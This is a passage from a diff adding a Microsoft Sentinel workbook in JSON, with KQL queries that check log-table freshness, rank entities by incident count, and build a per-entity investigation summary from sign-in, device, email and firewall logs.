\"Microsoft Defender XDR connector, device events\"),\n    (DeviceNetworkEvents | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"DeviceNetworkEvents\", [\"Used for\"] = \"Device connections\", [\"How to connect\"] = \"Microsoft Defender XDR connector, device events\"),\n    (EmailEvents | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"EmailEvents\", [\"Used for\"] = \"Email\", [\"How to connect\"] = \"Microsoft Defender XDR connector, email events\"),\n    (CloudAppEvents | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"CloudAppEvents\", [\"Used for\"] = \"Cloud app activity\", [\"How to connect\"] = \"Microsoft Defender XDR connector, cloud app events\"),\n    (IdentityLogonEvents | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"IdentityLogonEvents\", [\"Used for\"] = \"Active Directory\", [\"How to connect\"] = \"Microsoft Defender XDR connector, identity events\"),\n    (CommonSecurityLog | summarize Rows = count(), Newest = max(TimeGenerated) | extend Table = \"CommonSecurityLog\", [\"Used for\"] = \"Firewalls and proxies\", [\"How to connect\"] = \"Common Event Format connector\")\n| extend State = case(Rows == 0, \"No data\", Newest < T0 - 1d, \"Stale\", \"Receiving\")\n| project Table, State, Newest, [\"Used for\"], [\"How to connect\"]\n| order by State desc, Table asc",
+              "size": 4,
+              "title": "Tables used, last 7 days",
+              "timeContext": {
+                "durationMs": 604800000
+              },
+              "queryType": 0,
+              "resourceType": "microsoft.operationalinsights/workspaces",
+              "crossComponentResources": [
+                "{Workspace}"
+              ],
+              "visualization": "table",
+              "gridSettings": {
+                "formatters": [
+                  {
+                    "columnMatch": "State",
+                    "formatter": 18,
+                    "formatOptions": {
+                      "thresholdsOptions": "icons",
+                      "thresholdsGrid": [
+                        {
+                          "operator": "==",
+                          "thresholdValue": "Receiving",
+                          "representation": "success",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "==",
+                          "thresholdValue": "Stale",
+                          "representation": "2",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "==",
+                          "thresholdValue": "No data",
+                          "representation": "disabled",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "Default",
+                          "thresholdValue": null,
+                          "representation": "Blank",
+                          "text": "{0}{1}"
+                        }
+                      ],
+                      "customColumnWidthSetting": "16ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Table",
+                    "formatter": 1,
+                    "formatOptions": {
+                      "customColumnWidthSetting": "26ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Newest",
+                    "formatter": 6,
+                    "formatOptions": {
+                      "customColumnWidthSetting": "22ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Used for",
+                    "formatter": 1,
+                    "formatOptions": {
+                      "customColumnWidthSetting": "42ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "How to connect",
+                    "formatter": 1
+                  }
+                ],
+                "rowLimit": 250,
+                "labelSettings": [
+                  {
+                    "columnId": "State",
+                    "label": "Status"
+                  },
+                  {
+                    "columnId": "Newest",
+                    "label": "Last record"
+                  }
+                ]
+              }
+            },
+            "name": "sources"
+          }
+        ]
+      },
+      "name": "help",
+      "conditionalVisibility": {
+        "parameterName": "Help",
+        "comparison": "isEqualTo",
+        "value": "on"
+      },
+      "styleSettings": {
+        "showBorder": true
+      }
+    },
+    {
+      "type": 9,
+      "content": {
+        "version": "KqlParameterItem/1.0",
+        "parameters": [
+          {
+            "id": "8b96cad6-6021-5fd0-9007-d1a98ad032f3",
+            "version": "KqlParameterItem/1.0",
+            "name": "Entity",
+            "type": 1,
+            "label": "Entity",
+            "description": "Account, device, IP address, file, hash, URL or domain. Partial names match.",
+            "isGlobal": true,
+            "value": ""
+          }
+        ],
+        "style": "above",
+        "queryType": 0,
+        "resourceType": "microsoft.operationalinsights/workspaces"
+      },
+      "name": "search"
+    },
+    {
+      "type": 12,
+      "content": {
+        "version": "NotebookGroup/1.0",
+        "groupType": "editable",
+        "items": [
+          {
+            "type": 1,
+            "content": {
+              "json": "Enter an entity above or select one below."
+            },
+            "name": "start text"
+          },
+          {
+            "type": 3,
+            "content": {
+              "version": "KqlItem/1.0",
+              "query": "let Zone = \"{TimeZone}\";\n{Source}\nlet Start = datetime({TimeRange:startISO});\n\nlet EntityRows = (T:(SystemAlertId:string, Entities:string)) {\n    T\n    | mv-expand E = parse_json(Entities)\n    | extend Kind = tolower(tostring(E.Type))\n    | extend Entity = tolower(case(\n        Kind == \"account\", case(\n            isnotempty(E.Name) and isnotempty(E.UPNSuffix), strcat(E.Name, \"@\", E.UPNSuffix),\n            isnotempty(E.UserPrincipalName), tostring(E.UserPrincipalName),\n            isnotempty(E.Name), tostring(E.Name),\n            tostring(E.AadUserId)),\n        Kind == \"ip\", tostring(E.Address),\n        Kind == \"host\", tostring(E.HostName),\n        Kind == \"file\", tostring(E.Name),\n        Kind == \"filehash\", tostring(E.Value),\n        Kind == \"url\", tostring(E.Url),\n        Kind == \"dns\", tostring(E.DomainName),\n        Kind == \"mailbox\", tostring(E.MailboxPrimaryAddress),\n        Kind == \"azure-resource\", tostring(split(tostring(E.ResourceId), \"/\")[-1]),\n        Kind == \"process\", tostring(E.CommandLine),\n        \"\"))\n    | where isnotempty(Entity)\n    | distinct SystemAlertId, Kind, Entity\n};\n\nSecurityAlert\n| where TimeGenerated > Start\n| project SystemAlertId, Entities\n| invoke EntityRows()\n| where Kind in (\"account\", \"host\", \"ip\")\n| join kind=inner (SecurityIncident | where TimeGenerated > Start | summarize arg_max(LastModifiedTime, *) by IncidentName | mv-expand Alert = AlertIds to typeof(string) | extend Tactic = tostring(AdditionalData.tactics[0])) on $left.SystemAlertId == $right.Alert\n| summarize Incidents = dcount(IncidentName), Open = dcountif(IncidentName, Status != \"Closed\"), Real = dcountif(IncidentName, Classification == \"TruePositive\"), Kinds = dcount(Title), Tactics = make_set(Tactic, 8), Last = max(CreatedTime) by Kind, Entity\n| extend Type = case(Kind == \"account\", \"Account\", Kind == \"host\", \"Device\", \"IP address\")\n| order by Kinds desc, Open desc, Incidents desc\n| take 30\n| project Type, Entity, [\"Incident types\"] = Kinds, Incidents, Open, [\"True positive\"] = Real, Tactics = replace_regex(strcat_array(Tactics, \", \"), @\"([a-z])([A-Z])\", @\"\\1 \\2\"), Last",
+              "size": 0,
+              "title": "Entities by number of incident types",
+              "noDataMessage": "No incidents with an account, device or IP address in the selected time range.",
+              "noDataMessageStyle": 4,
+              "timeContext": {
+                "durationMs": 7776000000
+              },
+              "exportedParameters": [
+                {
+                  "fieldName": "Entity",
+                  "parameterName": "Entity",
+                  "parameterType": 1,
+                  "defaultValue": ""
+                }
+              ],
+              "queryType": 0,
+              "resourceType": "microsoft.operationalinsights/workspaces",
+              "crossComponentResources": [
+                "{Workspace}"
+              ],
+              "visualization": "table",
+              "gridSettings": {
+                "formatters": [
+                  {
+                    "columnMatch": "Type",
+                    "formatter": 18,
+                    "formatOptions": {
+                      "thresholdsOptions": "icons",
+                      "thresholdsGrid": [
+                        {
+                          "operator": "==",
+                          "thresholdValue": "Account",
+                          "representation": "info",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "==",
+                          "thresholdValue": "Device",
+                          "representation": "Normal",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "==",
+                          "thresholdValue": "IP address",
+                          "representation": "Globe",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "Default",
+                          "thresholdValue": null,
+                          "representation": "Blank",
+                          "text": "{0}{1}"
+                        }
+                      ],
+                      "customColumnWidthSetting": "14ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Entity",
+                    "formatter": 1,
+                    "formatOptions": {
+                      "customColumnWidthSetting": "36ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Incident types",
+                    "formatter": 8,
+                    "formatOptions": {
+                      "min": 0,
+                      "palette": "orange",
+                      "customColumnWidthSetting": "16ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Incidents",
+                    "formatter": 4,
+                    "formatOptions": {
+                      "min": 0,
+                      "palette": "blue",
+                      "customColumnWidthSetting": "13ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Open",
+                    "formatter": 4,
+                    "formatOptions": {
+                      "min": 0,
+                      "palette": "orange",
+                      "customColumnWidthSetting": "10ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "True positive",
+                    "formatter": 4,
+                    "formatOptions": {
+                      "min": 0,
+                      "palette": "redBright",
+                      "customColumnWidthSetting": "14ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Tactics",
+                    "formatter": 1,
+                    "formatOptions": {
+                      "customColumnWidthSetting": "60ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Last",
+                    "formatter": 6
+                  }
+                ],
+                "rowLimit": 250,
+                "filter": true,
+                "labelSettings": [
+                  {
+                    "columnId": "Last",
+                    "label": "Last incident"
+                  }
+                ]
+              }
+            },
+            "name": "start list"
+          }
+        ]
+      },
+      "name": "start",
+      "conditionalVisibility": {
+        "parameterName": "Entity",
+        "comparison": "isEqualTo",
+        "value": ""
+      }
+    },
+    {
+      "type": 12,
+      "content": {
+        "version": "NotebookGroup/1.0",
+        "groupType": "editable",
+        "items": [
+          {
+            "type": 3,
+            "content": {
+              "version": "KqlItem/1.0",
+              "query": "let Zone = \"{TimeZone}\";\n{Source}\nlet Q = trim(@\"\\s+\", \"{Entity:escapejson}\");\nlet Short = tostring(split(Q, \"@\")[0]);\nlet Start = datetime({TimeRange:startISO});\nlet End = datetime({TimeRange:endISO});\nlet SignIns = (From:datetime, To:datetime) { SigninLogs\n    | where TimeGenerated between (From .. To)\n    | where UserPrincipalName has Q or IPAddress =~ Q or tostring(DeviceDetail.displayName) has Q\n    | project TimeGenerated, Action = strcat(\"Sign-in: \", AppDisplayName), Who = UserPrincipalName, Device = tostring(DeviceDetail.displayName), Address = IPAddress, Object = AppDisplayName, Result = iff(ResultType == \"0\", \"Success\", \"Failure\"), Note = Both(Location, iff(ResultType == \"0\", \"\", strcat(ResultType, \" \", ResultDescription)))\n    | extend Source = \"Sign-ins\" };\nlet Directory = (From:datetime, To:datetime) { AuditLogs\n    | where TimeGenerated between (From .. To)\n    | extend Who = coalesce(tostring(InitiatedBy.user.userPrincipalName), tostring(InitiatedBy.app.displayName)), Address = tostring(InitiatedBy.user.ipAddress), Object = coalesce(tostring(TargetResources[0].userPrincipalName), tostring(TargetResources[0].displayName))\n    | where Who has Q or Address =~ Q or Object has Q\n    | project TimeGenerated, Action = OperationName, Who, Device = \"\", Address, Object, Result = iff(Result =~ \"success\", \"Success\", \"Failure\"), Note = Category\n    | extend Source = \"Entra ID changes\" };\nlet Office = (From:datetime, To:datetime) { OfficeActivity\n    | where TimeGenerated between (From .. To)\n    | where UserId has Q or ClientIP has Q or SourceFileName has Q\n    | project TimeGenerated, Action = Operation, Who = UserId, Device = \"\", Address = ClientIP, Object = coalesce(SourceFileName, OfficeObjectId), Result = \"Success\", Note = iff(Operation has \"InboxRule\", Parameters, OfficeWorkload)\n    | extend Source = \"Microsoft 365 audit\" };\nlet Azure = (From:datetime, To:datetime) { AzureActivity\n    | where TimeGenerated between (From .. To)\n    | where Caller has Q or CallerIpAddress =~ Q or _ResourceId has Q\n    | project TimeGenerated, Action = OperationNameValue, Who = Caller, Device = \"\", Address = CallerIpAddress, Object = _ResourceId, Result = iff(ActivityStatusValue startswith \"Fail\", \"Failure\", \"Success\"), Note = ResourceGroup\n    | extend Source = \"Azure activity\" };\nlet Mail = (From:datetime, To:datetime) { EmailEvents\n    | where TimeGenerated between (From .. To)\n    | where RecipientEmailAddress has Q or SenderFromAddress has Q or SenderFromDomain =~ Q or SenderIPv4 == Q or Subject has Q\n    | project TimeGenerated, Action = strcat(\"Email \", tolower(EmailDirection), \", \", tolower(DeliveryAction)), Who = iff(EmailDirection == \"Outbound\", SenderFromAddress, RecipientEmailAddress), Device = \"\", Address = SenderIPv4, Object = iff(EmailDirection == \"Outbound\", RecipientEmailAddress, SenderFromAddress), Result = iff(DeliveryAction == \"Blocked\", \"Failure\", \"Success\"), Note = Both(Subject, ThreatTypes)\n    | extend Source = \"Email\" };\nlet Clicks = (From:datetime, To:datetime) { UrlClickEvents\n    | where TimeGenerated between (From .. To)\n    | where AccountUpn has Q or IPAddress == Q or Url has Q\n    | project TimeGenerated, Action = case(ActionType == \"ClickAllowed\", \"URL click allowed\", IsClickedThrough, \"URL click through warning\", \"URL click blocked\"), Who = AccountUpn, Device = \"\", Address = IPAddress, Object = Url, Result = iff(ActionType == \"ClickAllowed\" or IsClickedThrough, \"Success\", \"Failure\"), Note = Both(Workload, ThreatTypes)\n    | extend Source = \"URL clicks\" };\nlet Processes = (From:datetime, To:datetime) { DeviceProcessEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or AccountUpn has Q or AccountName =~ Short or FileName =~ Q or SHA256 =~ Q\n    | project TimeGenerated, Action = strcat(\"Process created: \", FileName), Who = coalesce(AccountUpn, AccountName), Device = DeviceName, Address = \"\", Object = FileName, Result = \"Success\", Note = ProcessCommandLine\n    | extend Source = \"Device processes\" };\nlet Network = (From:datetime, To:datetime) { DeviceNetworkEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or RemoteIP == Q or RemoteUrl has Q or InitiatingProcessAccountUpn has Q\n    | project TimeGenerated, Action = strcat(\"Connection: \", InitiatingProcessFileName), Who = InitiatingProcessAccountUpn, Device = DeviceName, Address = RemoteIP, Object = RemoteUrl, Result = iff(ActionType has \"Fail\", \"Failure\", \"Success\"), Note = strcat(\"Port \", RemotePort)\n    | extend Source = \"Device network\" };\nlet Files = (From:datetime, To:datetime) { DeviceFileEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or FileName =~ Q or SHA256 =~ Q or FileOriginUrl has Q or InitiatingProcessAccountName =~ Short\n    | project TimeGenerated, Action = strcat(\"File created: \", InitiatingProcessFileName), Who = coalesce(InitiatingProcessAccountUpn, InitiatingProcessAccountName), Device = DeviceName, Address = \"\", Object = FileName, Result = \"Success\", Note = Both(FolderPath, FileOriginUrl)\n    | extend Source = \"Device files\" };\nlet Logons = (From:datetime, To:datetime) { DeviceLogonEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or AccountName =~ Short or RemoteIP == Q\n    | project TimeGenerated, Action = strcat(\"Logon: \", LogonType), Who = AccountName, Device = DeviceName, Address = RemoteIP, Object = \"\", Result = iff(ActionType == \"LogonSuccess\", \"Success\", \"Failure\"), Note = Both(iff(IsLocalAdmin, \"Local administrator\", \"\"), FailureReason)\n    | extend Source = \"Device logons\" };\nlet Domain = (From:datetime, To:datetime) { union isfuzzy=true\n        (IdentityLogonEvents\n        | where AccountUpn has Q or AccountName =~ Short or DeviceName has Q or TargetDeviceName has Q or IPAddress == Q\n        | project TimeGenerated, Action = strcat(\"Logon: \", Protocol, \", \", LogonType), Who = AccountUpn, Device = DeviceName, Address = IPAddress, Object = TargetDeviceName, Result = iff(ActionType == \"LogonSuccess\", \"Success\", \"Failure\"), Note = FailureReason),\n        (IdentityDirectoryEvents\n        | where AccountUpn has Q or AccountName =~ Short or DeviceName has Q or TargetAccountUpn has Q or IPAddress == Q\n        | project TimeGenerated, Action = ActionType, Who = AccountUpn, Device = DeviceName, Address = IPAddress, Object = coalesce(TargetAccountUpn, TargetDeviceName), Result = \"Success\", Note = tostring(AdditionalFields)),\n        (IdentityQueryEvents\n        | where AccountUpn has Q or AccountName =~ Short or DeviceName has Q or IPAddress == Q\n        | project TimeGenerated, Action = ActionType, Who = AccountUpn, Device = DeviceName, Address = IPAddress, Object = QueryTarget, Result = \"Success\", Note = Query)\n    | where TimeGenerated between (From .. To)\n    | extend Source = \"Active Directory\" };\nlet CloudApps = (From:datetime, To:datetime) { CloudAppEvents\n    | where TimeGenerated between (From .. To)\n    | where AccountDisplayName has Q or AccountId has Q or IPAddress == Q or ObjectName has Q\n    | project TimeGenerated, Action = ActionType, Who = AccountDisplayName, Device = \"\", Address = IPAddress, Object = ObjectName, Result = \"Success\", Note = Application\n    | extend Source = \"Cloud apps\" };\nlet Firewall = (From:datetime, To:datetime) { CommonSecurityLog\n    | where TimeGenerated between (From .. To)\n    | where SourceIP == Q or DestinationIP == Q or SourceUserName has Q or DestinationHostName has Q or DeviceName has Q or RequestURL has Q\n    | project TimeGenerated, Action = strcat(DeviceProduct, \" \", DeviceAction), Who = SourceUserName, Device = coalesce(DeviceName, Computer), Address = iff(SourceIP == Q, DestinationIP, SourceIP), Object = coalesce(DestinationHostName, RequestURL), Result = iff(DeviceAction has_any (\"deny\", \"drop\", \"block\", \"reset\"), \"Failure\", \"Success\"), Note = Activity\n    | extend Source = \"Firewalls and proxies\" };\n\nlet Seen = (From:datetime, To:datetime) { union isfuzzy=true {Tables} };\nlet S = materialize(Seen(Start, End));\n\nlet B = materialize(Seen(Start - 30d, Start));\nlet Origin = dynamic([\"Sign-ins\", \"Entra ID changes\", \"Microsoft 365 audit\", \"Cloud apps\", \"Azure activity\"]);\nlet OldSources = toscalar(B | summarize make_set(Source));\nlet OldPlaces = toscalar(B | where Source in (Origin) | summarize make_set(Address, 10000));\nlet Fresh = array_length(OldSources) == 0;\n\nlet Mentions = materialize(SecurityAlert\n    | where TimeGenerated > ago(90d) and Entities has Short\n    | summarize arg_max(TimeGenerated, *) by SystemAlertId);\nlet Cases = materialize(SecurityIncident\n    | where TimeGenerated > ago(90d)\n    | summarize arg_max(LastModifiedTime, *) by IncidentName\n    | mv-expand Alert = AlertIds to typeof(string)\n    | join kind=inner (Mentions | project SystemAlertId, Tactics, ProductName) on $left.Alert == $right.SystemAlertId\n    | summarize arg_max(LastModifiedTime, *) by IncidentName\n    | extend Verdict = case(Status != \"Closed\", \"Open\", Classification == \"TruePositive\", \"True positive\", Classification == \"BenignPositive\", \"Benign positive\", Classification == \"FalsePositive\", \"False positive\", \"Undetermined\"));\n\nlet Votes = toscalar(S | summarize P = countif(Who has Short), D = countif(Device has Q), O = countif(Object has Q) | project pack_array(P, D, O));\nlet Kind = case(\n    Q matches regex @\"^\\d+\\.\\d+\\.\\d+\\.\\d+$\" or (Q contains \":\" and Q matches regex @\"^[0-9a-fA-F:]+$\"), \"IP address\",\n    strlen(Q) in (32, 40, 64) and Q matches regex @\"^[0-9a-fA-F]+$\", \"File hash\",\n    Q startswith \"http\", \"URL\",\n    tolong(Votes[1]) > 0 and tolong(Votes[1]) >= tolong(Votes[0]) and Q !has \"@\", \"Device\",\n    tolong(Votes[0]) > 0 or Q has \"@\", \"Account\",\n    Q contains \".\", \"Domain or file\",\n    \"Unknown type\");\nlet Person = IdentityInfo\n    | where TimeGenerated > ago(21d) and AccountUPN has Short\n    | summarize arg_max(TimeGenerated, *) by AccountUPN\n    | take 1\n    | project A = strcat(coalesce(JobTitle, \"No job title\"), \", \", coalesce(Department, \"no department\"), iff(IsAccountEnabled, \"\", \", disabled\")), B = strcat(iff(array_length(AssignedRoles) > 0, strcat(\"Entra roles: \", strcat_array(AssignedRoles, \", \"), \". \"), \"\"), iff(array_length(GroupMembership) > 0, strcat(\"Groups: \", strcat_array(array_slice(GroupMembership, 0, 5), \", \")), \"\"));\nlet Machine = DeviceInfo\n    | where TimeGenerated > ago(30d) and DeviceName has Q\n    | summarize arg_max(TimeGenerated, *) by DeviceId\n    | take 1\n    | project A = strcat(OSPlatform, \" \", tolower(DeviceType), iff(isempty(MachineGroup), \"\", strcat(\", \", MachineGroup))), B = strcat(\"Sensor \", tolower(coalesce(SensorHealthState, \"unknown\")), \", exposure \", tolower(coalesce(ExposureLevel, \"unknown\")), iff(IsInternetFacing, \", internet facing\", \"\"), \". Users: \", coalesce(strcat_array(extract_all(@'\"UserName\":\\s*\"([^\"]+)\"', tostring(LoggedOnUsers)), \", \"), \"none recorded\"));\nlet Where = print G = geo_info_from_ip_address(Q)\n    | project A = strcat(iff(ipv4_is_private(Q), \"Private\", \"Public\"), iff(isnotempty(G.country), strcat(\", \", G.city, iff(isnotempty(G.city), \", \", \"\"), G.country), \"\")), B = \"\";\nlet NewPlaces = materialize(S\n    | where Kind == \"Account\" and array_length(OldPlaces) > 0 and Source in (Origin) and isnotempty(Address) and Result == \"Success\"\n    | where not(set_has_element(OldPlaces, Address)) and not(ipv4_is_private(Address))\n    | summarize First = min(TimeGenerated) by Address\n    | top 5 by First asc);\nlet Company = SigninLogs\n    | where TimeGenerated between (Start - 14d .. End) and IPAddress in (NewPlaces | project Address)\n    | summarize Tried = dcount(UserPrincipalName), Location = take_any(Location) by Address = IPAddress;\nlet Doors = SigninLogs\n    | where Kind == \"IP address\" and TimeGenerated between (Start - 14d .. End) and IPAddress == Q\n    | summarize Tried = dcount(UserPrincipalName), In = make_set_if(UserPrincipalName, ResultType == \"0\", 5)\n    | where Tried > 0;\nlet Rare = S\n    | where Kind == \"Device\" and Source == \"Device processes\"\n    | summarize First = min(TimeGenerated) by Object\n    | join kind=inner (DeviceProcessEvents | where TimeGenerated between (Start .. End) | summarize Devices = dcount(DeviceId) by Object = FileName) on Object\n    | where Devices == 1\n    | top 6 by First asc\n    | summarize Parts = make_list(Object)\n    | where array_length(Parts) > 0;\nlet Checks = union\n    (union (Person | where Kind == \"Account\" | extend P = 1), (Machine | where Kind == \"Device\" | extend P = 1), (Where | where Kind == \"IP address\" | extend P = 1), (print A = \"No directory details\", B = \"\", P = 2) | top 1 by P asc | project O = 1, State = \"Info\", Check = Kind, Result = A, Details = B),\n    (S | summarize N = count(), F = min(TimeGenerated), L = max(TimeGenerated), Sources = dcount(Source)\n        | project O = 2, State = iff(N > 0 and Fresh, \"Warning\", \"Info\"), Check = \"Activity\", Result = iff(N == 0, \"No records\", strcat(Some(N, \"record\", \"records\"), \", \", Some(Sources, \"source\", \"sources\"))), Details = iff(N == 0, \"\", strcat(Day(F), \" \", Clock(F), \" to \", Day(L), \" \", Clock(L), iff(Fresh, \". No records in the previous 30 days\", \"\")))),\n    (Cases | summarize N = count(), Real = countif(Verdict == \"True positive\"), Open = countif(Verdict == \"Open\"), Other = countif(Verdict !in (\"True positive\", \"Open\")), T = dcount(Tactics)\n        | project O = 3, State = case(Open > 0 or Real > 0, \"Critical\", N > 0, \"Info\", \"Healthy\"), Check = \"Incidents, 90 days\", Result = iff(N == 0, \"None\", strcat(N, \": \", Open, \" open, \", Real, \" true positive\")), Details = iff(N == 0, \"\", strcat(Other, \" other classifications. \", Some(T, \"tactic\", \"tactics\")))),\n    (ThreatIntelIndicators\n        | where TimeGenerated > ago(30d) and ObservableValue =~ Q\n        | summarize arg_max(TimeGenerated, *) by ObservableValue\n        | project O = 4, State = \"Critical\", Check = \"Threat intelligence\", Result = strcat(\"Match, confidence \", Confidence), Details = SourceSystem),\n    (NewPlaces\n        | join kind=leftouter Company on Address\n        | order by First asc\n        | summarize N = count(), Parts = make_list(strcat(Address, iff(isempty(Location), \"\", strcat(\" (\", Location, \")\")), \" from \", Day(First), \" \", Clock(First), iff(Tried > 1, strcat(\", \", Tried, \" accounts attempted\"), \"\")))\n        | where N > 0\n        | project O = 5, State = \"Warning\", Check = \"New IP addresses\", Result = tostring(N), Details = strcat_array(Parts, \"; \")),\n    (Doors | project O = 5, State = case(Tried > 5 and array_length(In) > 0, \"Critical\", Tried > 5, \"Warning\", \"Info\"), Check = \"Sign-in attempts\", Result = strcat(Some(Tried, \"account\", \"accounts\"), \", \", array_length(In), \" succeeded\"), Details = strcat_array(In, \", \")),\n    (Rare | project O = 6, State = \"Warning\", Check = \"Processes on no other device\", Result = tostring(array_length(Parts)), Details = strcat_array(Parts, \", \")),\n    (S | summarize Bad = countif(Result == \"Failure\"), All = count() | where Bad > 20 | project O = 7, State = \"Warning\", Check = \"Failed attempts\", Result = strcat(Bad, \" of \", All, \" records\"), Details = \"\");\nChecks\n| order by O asc\n| project State, Check, Result, Details",
+              "size": 3,
+              "title": "{Entity}",
+              "timeContext": {
+                "durationMs": 7776000000
+              },
+              "queryType": 0,
+              "resourceType": "microsoft.operationalinsights/workspaces",
+              "crossComponentResources": [
+                "{Workspace}"
+              ],
+              "visualization": "table",
+              "gridSettings": {
+                "formatters": [
+                  {
+                    "columnMatch": "State",
+                    "formatter": 18,
+                    "formatOptions": {
+                      "thresholdsOptions": "icons",
+                      "thresholdsGrid": [
+                        {
+                          "operator": "==",
+                          "thresholdValue": "Critical",
+                          "representation": "4",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "==",
+                          "thresholdValue": "Warning",
+                          "representation": "2",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "==",
+                          "thresholdValue": "Healthy",
+                          "representation": "success",
+                          "text": "{0}{1}"
+                        },
+                        {
+                          "operator": "Default",
+                          "thresholdValue": null,
+                          "representation": "info",
+                          "text": "{0}{1}"
+                        }
+                      ],
+                      "customColumnWidthSetting": "13ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Check",
+                    "formatter": 1,
+                    "formatOptions": {
+                      "customColumnWidthSetting": "27ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Result",
+                    "formatter": 1,
+                    "formatOptions": {
+                      "customColumnWidthSetting": "44ch"
+                    }
+                  },
+                  {
+                    "columnMatch": "Details",
+                    "formatter": 1
+                  }
+                ],
+                "rowLimit": 250,
+                "labelSettings": [
+                  {
+                    "columnId": "State",
+                    "label": "Status"
+                  },
+                  {
+                    "columnId": "Details",
+                    "label": "Details"
+                  }
+                ]
+              }
+            },
+            "name": "facts",
+            "styleSettings": {
+              "margin": "0 0 8px 0"
+            }
+          },
+          {
+            "type": 3,
+            "content": {
+              "version": "KqlItem/1.0",
+              "query": "let Zone = \"{TimeZone}\";\n{Source}\nlet Q = trim(@\"\\s+\", \"{Entity:escapejson}\");\nlet Short = tostring(split(Q, \"@\")[0]);\nlet Start = datetime({TimeRange:startISO});\nlet End = datetime({TimeRange:endISO});\nlet SignIns = (From:datetime, To:datetime) { SigninLogs\n    | where TimeGenerated between (From .. To)\n    | where UserPrincipalName has Q or IPAddress =~ Q or tostring(DeviceDetail.displayName) has Q\n    | project TimeGenerated, Action = strcat(\"Sign-in: \", AppDisplayName), Who = UserPrincipalName, Device = tostring(DeviceDetail.displayName), Address = IPAddress, Object = AppDisplayName, Result = iff(ResultType == \"0\", \"Success\", \"Failure\"), Note = Both(Location, iff(ResultType == \"0\", \"\", strcat(ResultType, \" \", ResultDescription)))\n    | extend Source = \"Sign-ins\" };\nlet Directory = (From:datetime, To:datetime) { AuditLogs\n    | where TimeGenerated between (From .. To)\n    | extend Who = coalesce(tostring(InitiatedBy.user.userPrincipalName), tostring(InitiatedBy.app.displayName)), Address = tostring(InitiatedBy.user.ipAddress), Object = coalesce(tostring(TargetResources[0].userPrincipalName), tostring(TargetResources[0].displayName))\n    | where Who has Q or Address =~ Q or Object has Q\n    | project TimeGenerated, Action = OperationName, Who, Device = \"\", Address, Object, Result = iff(Result =~ \"success\", \"Success\", \"Failure\"), Note = Category\n    | extend Source = \"Entra ID changes\" };\nlet Office = (From:datetime, To:datetime) { OfficeActivity\n    | where TimeGenerated between (From .. To)\n    | where UserId has Q or ClientIP has Q or SourceFileName has Q\n    | project TimeGenerated, Action = Operation, Who = UserId, Device = \"\", Address = ClientIP, Object = coalesce(SourceFileName, OfficeObjectId), Result = \"Success\", Note = iff(Operation has \"InboxRule\", Parameters, OfficeWorkload)\n    | extend Source = \"Microsoft 365 audit\" };\nlet Azure = (From:datetime, To:datetime) { AzureActivity\n    | where TimeGenerated between (From .. To)\n    | where Caller has Q or CallerIpAddress =~ Q or _ResourceId has Q\n    | project TimeGenerated, Action = OperationNameValue, Who = Caller, Device = \"\", Address = CallerIpAddress, Object = _ResourceId, Result = iff(ActivityStatusValue startswith \"Fail\", \"Failure\", \"Success\"), Note = ResourceGroup\n    | extend Source = \"Azure activity\" };\nlet Mail = (From:datetime, To:datetime) { EmailEvents\n    | where TimeGenerated between (From .. To)\n    | where RecipientEmailAddress has Q or SenderFromAddress has Q or SenderFromDomain =~ Q or SenderIPv4 == Q or Subject has Q\n    | project TimeGenerated, Action = strcat(\"Email \", tolower(EmailDirection), \", \", tolower(DeliveryAction)), Who = iff(EmailDirection == \"Outbound\", SenderFromAddress, RecipientEmailAddress), Device = \"\", Address = SenderIPv4, Object = iff(EmailDirection == \"Outbound\", RecipientEmailAddress, SenderFromAddress), Result = iff(DeliveryAction == \"Blocked\", \"Failure\", \"Success\"), Note = Both(Subject, ThreatTypes)\n    | extend Source = \"Email\" };\nlet Clicks = (From:datetime, To:datetime) { UrlClickEvents\n    | where TimeGenerated between (From .. To)\n    | where AccountUpn has Q or IPAddress == Q or Url has Q\n    | project TimeGenerated, Action = case(ActionType == \"ClickAllowed\", \"URL click allowed\", IsClickedThrough, \"URL click through warning\", \"URL click blocked\"), Who = AccountUpn, Device = \"\", Address = IPAddress, Object = Url, Result = iff(ActionType == \"ClickAllowed\" or IsClickedThrough, \"Success\", \"Failure\"), Note = Both(Workload, ThreatTypes)\n    | extend Source = \"URL clicks\" };\nlet Processes = (From:datetime, To:datetime) { DeviceProcessEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or AccountUpn has Q or AccountName =~ Short or FileName =~ Q or SHA256 =~ Q\n    | project TimeGenerated, Action = strcat(\"Process created: \", FileName), Who = coalesce(AccountUpn, AccountName), Device = DeviceName, Address = \"\", Object = FileName, Result = \"Success\", Note = ProcessCommandLine\n    | extend Source = \"Device processes\" };\nlet Network = (From:datetime, To:datetime) { DeviceNetworkEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or RemoteIP == Q or RemoteUrl has Q or InitiatingProcessAccountUpn has Q\n    | project TimeGenerated, Action = strcat(\"Connection: \", InitiatingProcessFileName), 